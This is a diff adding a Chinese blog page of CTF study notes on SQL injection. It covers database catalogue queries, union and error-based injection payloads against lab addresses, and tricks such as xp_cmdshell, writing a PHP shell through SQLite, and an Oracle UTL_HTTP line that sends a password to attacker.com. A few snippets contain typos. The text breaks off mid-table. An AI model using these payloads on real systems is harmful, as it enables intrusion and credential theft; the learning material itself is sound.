@@ -1,0 +1,1554 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>SQL 注入与文件上传 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>SQL 注入与文件上传</span></div>
+    <h1 class="board-h1">SQL 注入与文件上传</h1>
+    <div class="board-meta">SQL Injection / File Upload &nbsp;·&nbsp; 3 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">注入步骤、分类与宽字节，配多道 CTF 赛题 wp；上传侧覆盖校验绕过、双扩展名、.htaccess 与图片马，两套入口一次打通。</p>
+    <div class="board-topics">
+        <span class="board-chip">万能语句与注入步骤</span>
+        <span class="board-chip">数据类型与注入分类</span>
+        <span class="board-chip">宽字节注入</span>
+        <span class="board-chip">报错 / 盲注 / 堆叠</span>
+        <span class="board-chip">SQL 命令速查</span>
+        <span class="board-chip">上传黑白名单</span>
+        <span class="board-chip">双扩展名 / .htaccess</span>
+        <span class="board-chip">图片马</span>
+        <span class="board-chip">LitCTF-ezsql</span>
+        <span class="board-chip">极客大挑战 / 强网杯 wp</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">SQL 注入与文件上传知识点</a> <span class="board-count">注入步骤、sql 命令、注入分类、宽字节与文件上传</span></li>
+        <li><a href="#src-1">CTF 赛题 WriteUp 合集</a> <span class="board-count">EasySQL/LoveSQL/BabySQL/随便注/BabySQli/Hardsql + ACTF Upload</span></li>
+        <li><a href="#src-2">LitCTF-ezsql 题解</a> <span class="board-count">宽字节绕过、判断列数、数据提取与关键技巧</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">SQL 注入与文件上传知识点</h2>
+            <p class="board-src-note">注入步骤、sql 命令、注入分类、宽字节与文件上传</p>
+            <div class="content md-body">
+<h2>SQL注入</h2>
+<p>一、数据库</p>
+<h4>information_schema</h4>
+<p>information_schema包含<strong>所有mysql数据库的简要信息</strong></p>
+<p>其中有两个<strong>重要的数据表</strong></p>
+<ol>
+<li><strong>tables</strong></li>
+<li><strong>columns</strong></li>
+</ol>
+<p>tables表里有所有数据库的<strong>表名</strong>
+<strong>table_schema</strong>这一列存放的是数据库的名字
+<strong>table_name</strong>这一列是数据表的名字
+columns里有所有数据表的<strong>列名</strong></p>
+<h3>数据类型</h3>
+<p><strong>char</strong>  <strong>固定长度</strong>，不足补空格
+<strong>varchar</strong>   <strong>可变长度</strong>，只存实际字符 + 长度标识</p>
+<h4>补充的mysql系统对象</h4>
+<p><strong>information_schema</strong> 是MySQL 5.0+自带的<strong>系统信息库</strong>，但是该库的查询操作可能被<strong>WAF屏蔽</strong>，或缺少权限。
+当 <code>information_schema</code> 被<strong>==禁用/过滤/无权限==</strong>时，可以用以下系统对象获取表名、列名等结构信息。</p>
+<p><strong>mysql.innodb_table_stats</strong>
+存储InnoDB表统计信息，包含所有数据库名和表名。</p>
+<pre><code class="language-sql">SELECT table_name FROM mysql.innodb_table_stats WHERE database_name = database();
+</code></pre>
+<p><strong>mysql.innodb_index_stats</strong>
+存储InnoDB索引统计信息，包含数据库名、表名、索引名。</p>
+<pre><code class="language-sql">SELECT table_name FROM mysql.innodb_index_stats WHERE database_name = database();
+</code></pre>
+<p><strong>sys.schema_table_statistics_with_buffer</strong>
+sys库视图，包含表的缓冲和统计信息，也可以用来看表名。</p>
+<pre><code class="language-sql">SELECT table_name FROM sys.schema_table_statistics_with_buffer WHERE table_schema = database();
+</code></pre>
+<p><strong>sys.schema_auto_increment_columns</strong>
+sys库视图，记录自增列信息，可以辅助判断表结构。</p>
+<pre><code class="language-sql">SELECT table_name, column_name FROM sys.schema_auto_increment_columns WHERE table_schema = database();
+</code></pre>
+<p><strong>sys.schema_table_statistics</strong> 和 <strong>sys.x$schema_table_statistics</strong> 也存储表名：</p>
+<pre><code class="language-sql">SELECT table_name FROM sys.schema_table_statistics WHERE table_schema = database();
+</code></pre>
+<p><strong>无表名注入（反推表名）</strong>：
+当所有信息表都不可用时，可利用 <code>information_schema</code> 的<strong>==跨库关联==</strong> 或 MySQL 的 <code>SHOW</code> 命令子查询形式，或通过 <strong>==自连接报错==</strong> 获取数据。</p>
+<h4>其他数据库的系统对象</h4>
+<p><strong>PostgreSQL</strong>
+系统信息存储在 <code>pg_catalog</code> schema 和 <code>information_schema</code> 中。</p>
+<table>
+<thead>
+<tr>
+<th>查询目标</th>
+<th>SQL语句</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>所有表名</td>
+<td><code>SELECT tablename FROM pg_tables WHERE schemaname NOT IN ('pg_catalog','information_schema')</code></td>
+</tr>
+<tr>
+<td>所有列名</td>
+<td><code>SELECT column_name FROM information_schema.columns WHERE table_schema NOT IN ('pg_catalog','information_schema')</code></td>
+</tr>
+<tr>
+<td>当前数据库</td>
+<td><code>SELECT current_database()</code></td>
+</tr>
+<tr>
+<td>所有数据库</td>
+<td><code>SELECT datname FROM pg_database</code></td>
+</tr>
+<tr>
+<td>表的所有列</td>
+<td><code>SELECT column_name, data_type FROM information_schema.columns WHERE table_name='users'</code></td>
+</tr>
+<tr>
+<td>版本</td>
+<td><code>SELECT version()</code></td>
+</tr>
+<tr>
+<td>注释</td>
+<td><code>SELECT current_schemas(true)</code> 或用 <code>/**/</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>常用系统表：<code>pg_class</code>、<code>pg_attribute</code>、<code>pg_namespace</code>、<code>pg_database</code>、<code>pg_user</code></p>
+</blockquote>
+<p><strong>PostgreSQL 注入技巧</strong>：
+- <strong>堆叠查询</strong>：PostgreSQL支持 <code>;</code> 分隔的多语句，可通过分号直接执行额外SQL
+- <strong>文件读取</strong>：<code>COPY (select ...) TO '/tmp/out.txt'</code>
+- <strong>命令执行</strong>：利用 <code>COPY FROM PROGRAM</code>（需超级用户权限）
+- <strong>OOB外带</strong>：利用 <code>dblink</code> 或 <code>COPY TO PROGRAM</code> 发起外带请求</p>
+<p><strong>MSSQL (SQL Server)</strong>
+系统信息存储在<strong>系统表</strong>中。</p>
+<table>
+<thead>
+<tr>
+<th>查询目标</th>
+<th>SQL语句</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>所有数据库</td>
+<td><code>SELECT name FROM master..sysdatabases</code> 或 <code>SELECT DB_NAME(N)</code> 逐个遍历</td>
+</tr>
+<tr>
+<td>当前数据库</td>
+<td><code>SELECT DB_NAME()</code></td>
+</tr>
+<tr>
+<td>所有表名</td>
+<td><code>SELECT name FROM sysobjects WHERE xtype='U'</code></td>
+</tr>
+<tr>
+<td>所有列名</td>
+<td><code>SELECT name FROM syscolumns WHERE id=(SELECT id FROM sysobjects WHERE name='users')</code></td>
+</tr>
+<tr>
+<td>版本</td>
+<td><code>SELECT @@version</code></td>
+</tr>
+<tr>
+<td>当前用户</td>
+<td><code>SELECT SYSTEM_USER</code>  / <code>SELECT CURRENT_USER</code></td>
+</tr>
+<tr>
+<td>是否是DBA</td>
+<td><code>SELECT IS_SRVROLEMEMBER('sysadmin')</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>系统库：<code>master</code>、<code>msdb</code>、<code>tempdb</code>、<code>model</code>
+系统表：<code>sysobjects</code>、<code>syscolumns</code>、<code>sysdatabases</code>、<code>sysusers</code></p>
+</blockquote>
+<p><strong>MSSQL 注入技巧</strong>：
+- <strong>堆叠查询</strong>：MSSQL天然支持 <code>;</code> 分隔多语句
+- <strong>xp_cmdshell</strong>：<code>EXEC xp_cmdshell 'whoami'</code>（需DBA权限启用）
+- <strong>OPENROWSET / OPENDATASOURCE</strong>：外带数据到远程服务器
+- <strong>sp_makewebtask</strong>：写入文件（旧版本）</p>
+<p><strong>Oracle</strong>
+使用 <code>ALL_</code> / <code>DBA_</code> / <code>USER_</code> 三组视图。</p>
+<table>
+<thead>
+<tr>
+<th>查询目标</th>
+<th>SQL语句</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>所有表名</td>
+<td><code>SELECT table_name FROM all_tables</code></td>
+</tr>
+<tr>
+<td>当前用户表</td>
+<td><code>SELECT table_name FROM user_tables</code></td>
+</tr>
+<tr>
+<td>所有列名</td>
+<td><code>SELECT column_name FROM all_tab_columns WHERE table_name='USERS'</code></td>
+</tr>
+<tr>
+<td>当前数据库</td>
+<td><code>SELECT name FROM v$database</code> 或 <code>SELECT SYS.DATABASE_NAME FROM DUAL</code></td>
+</tr>
+<tr>
+<td>版本</td>
+<td><code>SELECT banner FROM v$version WHERE ROWNUM=1</code></td>
+</tr>
+<tr>
+<td>当前用户</td>
+<td><code>SELECT user FROM dual</code></td>
+</tr>
+<tr>
+<td>是否为DBA</td>
+<td><code>SELECT * FROM user_role_privs</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>视图前缀：<code>ALL_</code>（有权限的）、<code>DBA_</code>（全部，需DBA）、<code>USER_</code>（当前用户拥有的）
+特殊：<code>DUAL</code> 是默认的单行测试表；Oracle用 <code>||</code> 拼接字符串，不是 <code>CONCAT()</code></p>
+</blockquote>
+<p><strong>Oracle 注入技巧</strong>：
+- <strong>不能堆叠查询</strong>：Oracle 不支持 <code>;</code> 分割多语句
+- <strong>外带</strong>：利用 <code>UTL_HTTP</code> 包发起 HTTP 请求 <code>SELECT UTL_HTTP.REQUEST('http://attacker.com/'||(SELECT password FROM users WHERE ROWNUM=1)) FROM DUAL</code>
+- <strong>报错注入</strong>：<code>CTXSYS.DRITHSX.SN()</code>、<code>UTL_INADDR.GET_HOST_NAME()</code>、<code>DBMS_XMLGEN</code> 等</p>
+<p><strong>SQLite</strong>
+极其轻量，系统信息只有 <code>sqlite_master</code> 一张表。</p>
+<table>
+<thead>
+<tr>
+<th>查询目标</th>
+<th>SQL语句</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>所有表名</td>
+<td><code>SELECT name FROM sqlite_master WHERE type='table'</code> 或 <code>SELECT tbl_name FROM sqlite_master WHERE type='table'</code></td>
+</tr>
+<tr>
+<td>表结构（DDL）</td>
+<td><code>SELECT sql FROM sqlite_master WHERE type='table' AND name='users'</code></td>
+</tr>
+<tr>
+<td>所有列名</td>
+<td>无直接系统表，通过 <code>SELECT sql FROM sqlite_master WHERE tbl_name='users'</code> 解析<strong>建表语句</strong>获取字段名</td>
+</tr>
+<tr>
+<td>版本</td>
+<td><code>SELECT sqlite_version()</code></td>
+</tr>
+<tr>
+<td>盲注字符串</td>
+<td><code>SELECT char(65,66,67)</code> =&gt; <code>ABC</code></td>
+</tr>
+<tr>
+<td>无表名查列数据</td>
+<td>SQLite允许 <code>SELECT 1,2,3</code> 不指定表；若确认表结构可用 <code>UNION SELECT</code> 直接猜列数</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong>临时表</strong>：<code>sqlite_temp_master</code>
+SQLite 没有 <code>INFORMATION_SCHEMA</code>，没有 <code>SELECT ... INTO OUTFILE</code>，功能受限但<strong>简单</strong></p>
+</blockquote>
+<p><strong>SQLite 注入技巧</strong>：
+- <strong>写文件</strong>：<code>ATTACH DATABASE '/var/www/shell.php' AS x</code> 结合 <code>CREATE TABLE</code>
+- <strong>布尔盲注</strong>：<code>(SELECT CASE WHEN (1=1) THEN 1 ELSE 0 END)</code>
+- <strong>时间盲注</strong>：<code>(SELECT CASE WHEN (1=1) THEN randomblob(100000000) ELSE 0 END)</code>（利用大blob耗时）</p>
+<h3>sql注入步骤（万能语句' OR '1'='1' 为恒真）</h3>
+<p>1.查找<strong>注入点</strong>
+2.判断是<strong>字符型注入</strong>还是<strong>数字型注入</strong>  and 1=1 1=2 或 3-1
+3.若为字符型注入，判断<strong>闭合方式</strong>。   ' ,  "" , ') ,")这几种
+4.判断查询<strong>列数</strong>  group by  order by
+5.查询<strong>回显位置</strong></p>
+<h3>sql命令</h3>
+<h5>数据库的增删改查</h5>
+<p><strong>查看数据库</strong> <br />
+<code>show databases;</code></p>
+<p><strong>创建数据库，并选择字符集</strong>  <br />
+<code>create database employees charset utf8;</code></p>
+<p><strong>删除数据库</strong> <br />
+<code>drop database employees;</code></p>
+<p><strong>进入数据库</strong>
+<code>use employees</code></p>
+<p><strong>创建数据表</strong>
+<code>create table employee</code></p>
+<p><strong>写入表格信息及参数</strong></p>
+<pre><code class="language-sql">(
+id int,
+name varchar(40),
+sex char(4),
+birthday date,
+job varchar(100)
+);
+</code></pre>
+<p><strong>查看数据表信息</strong>
+<code>show full columns from employee;</code></p>
+<p><strong>查看数据表列表</strong>
+<code>select * from employee;</code></p>
+<p><strong>删除数据表</strong>
+<code>drop table employee</code></p>
+<p><strong>修改数据表名称为user</strong>
+<code>rename table employee to user;</code></p>
+<p><strong>修改字符集</strong>
+<code>alter table user character set utf8;</code></p>
+<p><strong>插入一行数据</strong></p>
+<pre><code class="language-sql">insert into user
+(
+        id,name,sex,birthday,job)
+values
+(
+        1,'ctfstu','male’,'1999-05-06','it)
+;
+</code></pre>
+<p>表中<strong>增加一列</strong></p>
+<pre><code class="language-sql">ALTER TABLE user ADD salary decimal(8,2)；
+</code></pre>
+<p>decimal是<strong>定点数类型</strong>（用于存储精确的小数）
+- decimal(M,D)  是固定格式：
+  - <code>M</code>（总位数）：表示数字的<strong>总长度（整数部分 + 小数部分）</strong>，这里<code>8</code>代表整个数字最多占 8 位；
+  - <code>D</code>（小数位数）：表示<strong>小数部分的位数</strong>，这里<code>2</code>代表保留 2 位小数。
+  表中<strong>修改一列</strong></p>
+<pre><code class="language-sql">UPDATE user set name='hankai' WHERE id=1;
+</code></pre>
+<p><strong>where 是限定语句</strong></p>
+<p><strong>删除列</strong></p>
+<pre><code class="language-sql">alart table user drop salary;
+</code></pre>
+<p><strong>删除行</strong></p>
+<pre><code class="language-sql">delete from user where id=1;
+</code></pre>
+<p><strong>删除表</strong></p>
+<pre><code class="language-sql">delete from user;
+</code></pre>
+<h4>基本查询语句</h4>
+<h5>Select</h5>
+<pre><code class="language-sql">select * from user where id=1;
+select * from user where id in ('4');   这种效果也一样
+</code></pre>
+<p><strong>select</strong> 后跟表中的<strong>列名</strong>
+<strong>from</strong>    后面跟<strong>表名</strong></p>
+<p><strong>子查询</strong>  先查询<strong>括号内的查询语句</strong></p>
+<pre><code class="language-sql">SELECT * FROM users WHERE id = (SELECT id FROM users WHERE username='admin');
+</code></pre>
+<h6>查询参数 union(联合查询)</h6>
+<pre><code class="language-sql">SELECT id FROM users UNION SELECT email_id FROM emails;
+</code></pre>
+<p>查询并合并数据显示</p>
+<p><strong>但是</strong>这种要求前后两个数据<strong>==列数相同==</strong></p>
+<pre><code class="language-sql">SELECT * FROM users WHERE id=1 UNION SELECT * FROM emails WHERE id=1;
+</code></pre>
+<p>这种会报错，因为mails表里只有<strong>2列数据</strong>，而users表里有<strong>3列数据</strong></p>
+<pre><code class="language-sql">SELECT * FROM users WHERE id=1 UNION SELECT *,3 FROM emails WHERE id=1;
+</code></pre>
+<p><strong>解决方法</strong>就是在后面<strong>填一个3</strong></p>
+<p>效果如图</p>
+<h6>group by</h6>
+<p><code>GROUP BY</code> 就是把数据库表里的<strong>相同特征的数据 “打包” 成一组</strong>，比如把所有 “男性” 数据放一组、所有 “女性” 数据放一组，把所有 “销售部” 数据放一组、所有 “技术部” 数据放一组。</p>
+<table>
+<thead>
+<tr>
+<th>姓名</th>
+<th>部门</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>张三</td>
+<td>销售部</td>
+</tr>
+<tr>
+<td>李四</td>
+<td>技术部</td>
+</tr>
+<tr>
+<td>王五</td>
+<td>销售部</td>
+</tr>
+<tr>
+<td>赵六</td>
+<td>技术部</td>
+</tr>
+<tr>
+<td>如果执行</td>
+<td></td>
+</tr>
+</tbody>
+</table>
+<pre><code class="language-sql">SELECT 部门 FROM 员工表 GROUP BY 部门;
+</code></pre>
+<p>则会显示
+| 部门   |
+| :----- |
+| 销售部 |
+| 技术部 |</p>
+<p><strong>判断数据有多少列</strong></p>
+<pre><code class="language-sql">SELECT * FROM users  GROUP BY 5;
+</code></pre>
+<p>可以用这种方法判断<strong>==数据有多少列==</strong>（group by N   <strong>N的意思就是按第几组数据进行分组</strong>，超过了列数显然就不行了）</p>
+<p>一个例子：</p>
+<pre><code class="language-sql">SELECT gender, COUNT(id) AS 人数
+FROM users
+GROUP BY gender;
+</code></pre>
+<p>原来的表
+| id   | username | gender | salary |
+| ---- | -------- | ------ | ------ |
+| 1    | 张三     | 男     | 5000   |
+| 2    | 李四     | 男     | 6000   |
+| 3    | 王五     | 女     | 5500   |
+| 4    | 赵六     | 女     | 7000   |</p>
+<p>执行后</p>
+<table>
+<thead>
+<tr>
+<th>gender</th>
+<th>人数</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>男</td>
+<td>2</td>
+</tr>
+<tr>
+<td>女</td>
+<td>2</td>
+</tr>
+</tbody>
+</table>
+<h6>order by</h6>
+<pre><code class="language-sql">SELECT * FROM users ORDER BY 1;
+</code></pre>
+<p>按第一列的数据<strong>==升序排列==</strong></p>
+<pre><code class="language-sql">SELECT * FROM users ORDER BY 1 desc;
+</code></pre>
+<p>按第一列的数据<strong>==降序排列==</strong></p>
+<h6>limit a,b</h6>
+<pre><code class="language-sql">SELECT * FROM users LIMIT 1,3;
+</code></pre>
+<p>限制<strong>输出的行数</strong>，从<strong>第0行开始</strong>
+a表示从<strong>第几行开始</strong>
+b表示<strong>输出的行数</strong></p>
+<h6>And和or</h6>
+<pre><code class="language-sql">SELECT * FROM users WHERE id=6 OR username='admin3';
+</code></pre>
+<pre><code class="language-sql">SELECT * FROM users WHERE id=6 AND username='admin3';
+</code></pre>
+<p>这两个好理解</p>
+<h6>group_concat</h6>
+<pre><code class="language-sql">SELECT GROUP_CONCAT(id,username,password) FROM users ;
+</code></pre>
+<p>将东西放<strong>到一行输出</strong></p>
+<h6>concat()</h6>
+<pre><code class="language-sql">concat(1,2)
+</code></pre>
+<p>把两个东西<strong>拼接起来</strong></p>
+<p>输出结果是12</p>
+<h5>查看当前<strong>数据库名称</strong></h5>
+<pre><code class="language-sql">SELECT DATABASE();
+</code></pre>
+<p>查看当前<strong>数据库版本</strong></p>
+<pre><code class="language-sql">SELECT version();
+</code></pre>
+<h3>注入分类</h3>
+<p>按<strong>查询字段</strong></p>
+<p><strong>==字符型==</strong> 输入参数为<strong>字符串</strong></p>
+<p>==<strong>数字型</strong>== 输入参数为<strong>整形</strong></p>
+<p><strong>==若是数字型，那么就不用判断闭合方式==</strong></p>
+<p>按<strong>注入方法</strong></p>
+<p>Union注入，报错注入，布尔注入，时间注入</p>
+<p><strong>判断是</strong>字符型注入还是数字型注入</p>
+<p>使用<strong>and 1=1 和 and 1=2</strong>来判断</p>
+<pre><code class="language-http">http://192.168.78.128/sql/Less-1?id=1 and 1=1
+http://192.168.78.128/sql/Less-1?id=1 and 1=2
+</code></pre>
+<p>如果这两种都能正常访问，则说明是<strong>==字符型注入==</strong></p>
+<p>反之则为<strong>==数字型注入==</strong></p>
+<h4>闭合方式</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;"></th>
+<th></th>
+<th></th>
+<th></th>
+<th></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">'</td>
+<td>"</td>
+<td>')</td>
+<td>")</td>
+<td>其他</td>
+</tr>
+</tbody>
+</table>
+<p>如何<strong>判断闭合方式</strong></p>
+<p>输入<strong>？id=2'</strong></p>
+<p>报错为
+<strong>'  '2'  '  LIMIT  0,1' atl line 1</strong></p>
+<p>说明闭合方式为      <strong>'</strong>     <strong>==单引号==</strong></p>
+<p><strong>闭合的作用</strong></p>
+<p><strong>==手工提交==</strong>闭合符号，<strong>==结束前一段查询语句==</strong>后面即可<strong>==加入其他语句==</strong>查询需要的参数</p>
+<p><strong>不需要的语句</strong>可以用注释符号<strong>'--+’</strong>或<strong>'#’</strong>或’<strong>%23’</strong>注释掉</p>
+<h4>Union注入</h4>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-1/?id=-1' union select 1,version(),database()--+
+</code></pre>
+<p><strong>==id=-1==</strong>时，<strong>第一行内容不存在</strong>，这样就可以<strong>显示第二行内容</strong></p>
+<p>查询<strong>当前数据库</strong>的<strong>==所有表名==</strong></p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-1/?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema = database() --+
+</code></pre>
+<p>查询当前<strong>数据表</strong>的<strong>==所有列名==</strong></p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-1/?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_schema = database() and table_name = 'users' --+
+</code></pre>
+<p>然后就可以查看所有<strong>用户名和密码了</strong></p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-1/?id=-1' union select 1,2,group_concat(username,'~',password) from users --+
+</code></pre>
+<p>'~'是添加的<strong>分隔符</strong>，方便看</p>
+<h4>报错注入</h4>
+<p><img alt="image-20260128102729127" src="D:\TyporaNote\Web安全\image-20260128102729127.png" /></p>
+<h4>extractValue报错注入</h4>
+<h5>extractValue()函数</h5>
+<p>函数extractValue()包含<strong>两个参数</strong></p>
+<p>第一个参数是<strong>==xml文档的对象名称==</strong>，第二个是<strong>==路径==</strong></p>
+<pre><code class="language-sql">select extractvalue(doc,'/book/author/surname')from xml
+</code></pre>
+<p>如果把第一个   <strong>/</strong>   写成   <strong>~</strong>   那么就会报错</p>
+<pre><code class="language-sql">select extractvalue(doc,'~book/author/surname')from xml
+</code></pre>
+<h5>例子</h5>
+<pre><code class="language-sql">select extractvalue(doc,concat(0x7e,(select database())))from xml
+</code></pre>
+<p><strong>0x7e</strong>就是   <strong>~</strong>   </p>
+<p>这样就可以利用报错显示<strong>==库名==</strong></p>
+<p>实际第一个<strong>参数doc</strong>可以随便写，都可以实现报错的目的</p>
+<pre><code class="language-sql">?id=100' union select 1,extractvalue(1,concat(0x7e, (select database())))--+
+</code></pre>
+<pre><code class="language-sql">?id=100' and 1=extractvalue(1,concat(0x7e,(select database())--+
+</code></pre>
+<p>这两种方法都可以</p>
+<p>但是报错注入只能<strong>==返回32个字符==</strong></p>
+<p>因此需要使用<strong>substring()函数</strong></p>
+<h5>substring()函数</h5>
+<p>控制字符串的显示</p>
+<p>第一个参数是<strong>字符串</strong>，第二个参数是从<strong>第几个字符显示</strong>，第三个参数是<strong>显示几个字符</strong></p>
+<pre><code class="language-sql">substring(1234567,1,3)
+</code></pre>
+<p>这个结果就是<strong>123</strong></p>
+<pre><code class="language-sql">http://192.168.14.129/sql/Less-5/?id=2' union select 1,2,extractvalue(1,concat(0x7e,substring((select group_concat(username,'~',password) from users),1,30)))--+
+</code></pre>
+<p>修改第二个参数1，就可以看到所有内容</p>
+<h4>updataxml报错注入</h4>
+<p>和extractvalue的原理基本相同</p>
+<pre><code class="language-sql">updataxml(doc,'/book','1')
+</code></pre>
+<p>第一个参数是<strong>==xml文档的对象名称==</strong>，第二个参数是<strong>==路径==</strong>，第三个参数是<strong>==新的数据==</strong></p>
+<h4>floor报错</h4>
+<h5>rand()函数</h5>
+<p>随机显示0-1之间的<strong>小数</strong></p>
+<pre><code class="language-sql">select rand() from users;
+</code></pre>
+<p>这是users这张表里有<strong>几行</strong>，rand函数就执行<strong>几次</strong></p>
+<table>
+<thead>
+<tr>
